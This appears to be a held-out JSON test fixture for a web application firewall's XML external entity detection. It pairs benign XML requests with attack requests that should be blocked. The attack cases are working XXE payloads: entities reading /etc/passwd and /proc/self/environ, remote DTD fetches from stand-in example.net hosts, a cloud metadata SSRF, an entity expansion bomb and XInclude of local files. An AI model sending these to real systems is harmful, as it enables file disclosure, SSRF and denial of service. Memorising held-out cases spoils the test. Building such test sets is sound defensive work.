@@ -1,0 +1,267 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for issue #160 (XML external entities and external DTDs). Self-authored, synthetic, example.com/.net/.org hosts only; not derived from GoTestWAF payload strings. Attack cases (expect=block) declare entities, reference an external DTD by SYSTEM identifier or use XInclude, in different XML media types and request placements. Benign cases (expect=allow) are ordinary XML documents, including DOCTYPEs with a public identifier and text that merely mentions entity syntax. Recorded on main before the fix; never tune against these cases, add new ones instead.",
+  "cases": [
+    {
+      "id": "atk-general-entity-file",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/invoices",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\"?>\n<!DOCTYPE invoice [<!ENTITY ref SYSTEM \"file:///etc/hostname\">]>\n<invoice><memo>&ref;</memo><total>10.00</total></invoice>",
+      "note": "General external entity reading a local file, referenced in an element."
+    },
+    {
+      "id": "atk-external-dtd-system",
+      "expect": "block",
+      "method": "POST",
+      "path": "/reports/upload",
+      "headers": {"Content-Type": "text/xml"},
+      "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE report SYSTEM \"http://dtd.example.net/report.dtd\"><report><title>q3</title></report>",
+      "note": "External DTD by SYSTEM identifier (out-of-band fetch), no internal subset."
+    },
+    {
+      "id": "atk-parameter-entity-oob",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/import",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<!DOCTYPE data [\n  <!ENTITY % remote SYSTEM \"http://oob.example.net/stage.dtd\">\n  %remote;\n]>\n<data>1</data>",
+      "note": "Parameter entity loading a remote DTD, no XML declaration."
+    },
+    {
+      "id": "atk-public-entity-declaration",
+      "expect": "block",
+      "method": "PUT",
+      "path": "/api/records/7",
+      "headers": {"Content-Type": "application/xml; charset=utf-8"},
+      "body": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % p PUBLIC \"-//Example//Stage//EN\" \"http://oob.example.org/p.dtd\"> %p;]><r/>",
+      "note": "Parameter entity with a PUBLIC identifier inside the internal subset; charset parameter on the media type."
+    },
+    {
+      "id": "atk-expansion-bomb",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/notes",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\"?><!DOCTYPE n [<!ENTITY a \"aaaaaaaaaa\"><!ENTITY b \"&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;\"><!ENTITY c \"&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;\">]><n>&c;</n>",
+      "note": "Nested internal entities (entity expansion denial of service), no external reference."
+    },
+    {
+      "id": "atk-soap-envelope-entity",
+      "expect": "block",
+      "method": "POST",
+      "path": "/services/orders",
+      "headers": {"Content-Type": "application/soap+xml; charset=utf-8"},
+      "body": "<?xml version=\"1.0\"?><!DOCTYPE e [<!ENTITY id SYSTEM \"file:///proc/self/environ\">]><soap:Envelope xmlns:soap=\"http://www.w3.org/2003/05/soap-envelope\"><soap:Body><getOrder><id>&id;</id></getOrder></soap:Body></soap:Envelope>",
+      "note": "External entity ahead of a SOAP 1.2 envelope."
+    },
+    {
+      "id": "atk-svg-entity",
+      "expect": "block",
+      "method": "POST",
+      "path": "/media/icons",
+      "headers": {"Content-Type": "image/svg+xml"},
+      "body": "<?xml version=\"1.0\" standalone=\"yes\"?><!DOCTYPE svg [<!ENTITY t SYSTEM \"file:///etc/timezone\">]><svg xmlns=\"http://www.w3.org/2000/svg\" width=\"64\" height=\"64\"><text x=\"4\" y=\"32\">&t;</text></svg>",
+      "note": "External entity in an SVG upload body."
+    },
+    {
+      "id": "atk-atom-entity",
+      "expect": "block",
+      "method": "POST",
+      "path": "/feeds/ingest",
+      "headers": {"Content-Type": "application/atom+xml"},
+      "body": "<?xml version=\"1.0\"?><!DOCTYPE feed [<!ENTITY s SYSTEM \"http://169.254.169.254/latest/meta-data/\">]><feed xmlns=\"http://www.w3.org/2005/Atom\"><title>&s;</title></feed>",
+      "note": "External entity pointing at a link-local metadata address (SSRF) in an Atom feed."
+    },
+    {
+      "id": "atk-sniffed-text-plain",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/convert",
+      "headers": {"Content-Type": "text/plain"},
+      "body": "<?xml version=\"1.0\"?><!DOCTYPE c [<!ENTITY x SYSTEM \"file:///etc/hostname\">]><c>&x;</c>",
+      "note": "XML document sent with a non-XML content type to a parser that sniffs."
+    },
+    {
+      "id": "atk-sniffed-octet-stream",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/convert",
+      "headers": {"Content-Type": "application/octet-stream"},
+      "body": "<!DOCTYPE c [<!ENTITY x SYSTEM \"http://oob.example.com/c\">]><c>&x;</c>",
+      "note": "DOCTYPE-first document with a binary content type."
+    },
+    {
+      "id": "atk-prolog-comment-whitespace",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/invoices",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "\n\t <?xml version=\"1.0\"?>\n<!-- exported by billing -->\n<!DOCTYPE\n\tinvoice\n\t[\n\t<!ENTITY\n\t\tref\n\t\tSYSTEM\n\t\t'file:///etc/passwd'\n\t>\n\t]\n>\n<invoice>&ref;</invoice>",
+      "note": "Leading whitespace, a comment, newlines and tabs inside the declarations, single-quoted system literal."
+    },
+    {
+      "id": "atk-xinclude",
+      "expect": "block",
+      "method": "POST",
+      "path": "/docs/render",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\"?><doc xmlns:xi=\"http://www.w3.org/2001/XInclude\"><section><xi:include parse=\"text\" href=\"file:///etc/hostname\"/></section></doc>",
+      "note": "XInclude of a local file, deep in the document, no DTD."
+    },
+    {
+      "id": "atk-xinclude-default-namespace",
+      "expect": "block",
+      "method": "POST",
+      "path": "/docs/render",
+      "headers": {"Content-Type": "text/xml"},
+      "body": "<doc><include xmlns=\"http://www.w3.org/2001/XInclude\" href=\"http://oob.example.net/part.xml\"/></doc>",
+      "note": "XInclude via a default namespace declaration on the element itself."
+    },
+    {
+      "id": "atk-system-dtd-relative",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/config",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\"?><!DOCTYPE config SYSTEM \"../../../../etc/app/config.dtd\"><config><mode>a</mode></config>",
+      "note": "SYSTEM DTD with a traversal path instead of a URL."
+    },
+    {
+      "id": "atk-json-string-xml",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/templates",
+      "headers": {"Content-Type": "application/json"},
+      "body": "{\"name\":\"t1\",\"xml\":\"<?xml version=\\\"1.0\\\"?><!DOCTYPE t [<!ENTITY x SYSTEM \\\"file:///etc/hostname\\\">]><t>&x;</t>\"}",
+      "note": "An XML document carried in a JSON string field that the application parses as XML."
+    },
+    {
+      "id": "atk-form-field-xml",
+      "expect": "block",
+      "method": "POST",
+      "path": "/import",
+      "headers": {"Content-Type": "application/x-www-form-urlencoded"},
+      "body": "source=upload&document=%3C%21DOCTYPE%20d%20%5B%3C%21ENTITY%20x%20SYSTEM%20%22file%3A%2F%2F%2Fetc%2Fhostname%22%3E%5D%3E%3Cd%3E%26x%3B%3C%2Fd%3E",
+      "note": "An XML document in a form field that the application parses as XML."
+    },
+    {
+      "id": "ben-soap-envelope",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/services/orders",
+      "headers": {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": "urn:example:orders:get"},
+      "body": "<?xml version=\"1.0\" encoding=\"utf-8\"?><soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:o=\"urn:example:orders\"><soap:Header/><soap:Body><o:getOrder><o:id>58213</o:id></o:getOrder></soap:Body></soap:Envelope>",
+      "note": "SOAP 1.1 request without a DTD."
+    },
+    {
+      "id": "ben-plist-public-doctype",
+      "expect": "allow",
+      "method": "PUT",
+      "path": "/mdm/checkin",
+      "headers": {"Content-Type": "application/x-apple-aspen-mdm-checkin"},
+      "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n<plist version=\"1.0\"><dict><key>MessageType</key><string>Authenticate</string><key>Topic</key><string>com.example.mdm</string></dict></plist>",
+      "note": "Property list with the standard public-identifier DOCTYPE, as device-management check-ins send."
+    },
+    {
+      "id": "ben-xhtml-strict",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/cms/pages",
+      "headers": {"Content-Type": "application/xhtml+xml"},
+      "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\"><html xmlns=\"http://www.w3.org/1999/xhtml\"><head><title>About</title></head><body><p>Opening hours &amp; directions.</p></body></html>",
+      "note": "Legacy XHTML 1.0 page with its public-identifier DOCTYPE."
+    },
+    {
+      "id": "ben-html5-doctype",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/cms/pages",
+      "headers": {"Content-Type": "application/xhtml+xml"},
+      "body": "<!DOCTYPE html><html xmlns=\"http://www.w3.org/1999/xhtml\"><head><title>News</title></head><body><p>Spring update</p></body></html>",
+      "note": "Polyglot HTML5 document: DOCTYPE without an identifier."
+    },
+    {
+      "id": "ben-rss-cdata-mentions-entity",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/feeds/ingest",
+      "headers": {"Content-Type": "application/rss+xml"},
+      "body": "<?xml version=\"1.0\"?><rss version=\"2.0\"><channel><title>Dev notes</title><item><title>Hardening XML parsers</title><description><![CDATA[Turn off DTD loading so a declaration such as <!ENTITY name SYSTEM \"uri\"> is rejected.]]></description></item></channel></rss>",
+      "note": "Article text about entity declarations inside CDATA."
+    },
+    {
+      "id": "ben-comment-mentions-dtd",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/config",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\"?><!-- previous format used an external DTD; removed in v3 --><config version=\"3\"><mode>strict</mode><retries>4</retries></config>",
+      "note": "A comment about DTDs, no declaration."
+    },
+    {
+      "id": "ben-predefined-and-char-refs",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/products",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\"?><product><name>Fish &amp; Chips &#8211; large</name><desc>Price &lt; 10 &#x20AC; &quot;today&quot;</desc></product>",
+      "note": "Predefined and numeric character references, no DTD."
+    },
+    {
+      "id": "ben-svg-icon",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/media/icons",
+      "headers": {"Content-Type": "image/svg+xml"},
+      "body": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" viewBox=\"0 0 24 24\"><defs><linearGradient id=\"g\"><stop offset=\"0\" stop-color=\"#0af\"/></linearGradient></defs><use xlink:href=\"#c\"/><circle id=\"c\" cx=\"12\" cy=\"12\" r=\"10\" fill=\"url(#g)\"/></svg>",
+      "note": "SVG icon with an internal xlink reference."
+    },
+    {
+      "id": "ben-sitemap-schema-location",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/seo/sitemaps",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><urlset xmlns=\"http://www.sitemaps.org/schemas/sitemap/0.9\" xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xsi:schemaLocation=\"http://www.sitemaps.org/schemas/sitemap/0.9 http://www.sitemaps.org/schemas/sitemap/0.9/sitemap.xsd\"><url><loc>https://www.example.com/</loc></url></urlset>",
+      "note": "Sitemap with an XML Schema location attribute."
+    },
+    {
+      "id": "ben-include-other-namespace",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/build/manifests",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\"?><build xmlns:xi=\"urn:example:build\"><xi:include path=\"lib/core\"/><include name=\"tests\"/></build>",
+      "note": "Elements named include with the xi prefix bound to a different namespace."
+    },
+    {
+      "id": "ben-json-mentions-doctype",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/tickets",
+      "headers": {"Content-Type": "application/json"},
+      "body": "{\"subject\":\"Import fails\",\"body\":\"Our export starts with a DOCTYPE line and an XML declaration; the importer says the version attribute is missing.\"}",
+      "note": "Support ticket that talks about DOCTYPEs in prose."
+    },
+    {
+      "id": "ben-maven-pom",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/artifacts/pom",
+      "headers": {"Content-Type": "application/xml"},
+      "body": "<?xml version=\"1.0\"?><project xmlns=\"http://maven.apache.org/POM/4.0.0\" xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xsi:schemaLocation=\"http://maven.apache.org/POM/4.0.0 https://maven.apache.org/xsd/maven-4.0.0.xsd\"><modelVersion>4.0.0</modelVersion><groupId>com.example</groupId><artifactId>demo</artifactId><version>1.2.0</version></project>",
+      "note": "Build descriptor with schema location."
+    },
+    {
+      "id": "ben-form-xml-snippet-no-dtd",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/import",
+      "headers": {"Content-Type": "application/x-www-form-urlencoded"},
+      "body": "source=paste&document=%3Corder%3E%3Cid%3E42%3C%2Fid%3E%3Cnote%3Eleave%20at%20door%3C%2Fnote%3E%3C%2Forder%3E",
+      "note": "An XML document without a DTD in a form field."
+    }
+  ]
+}
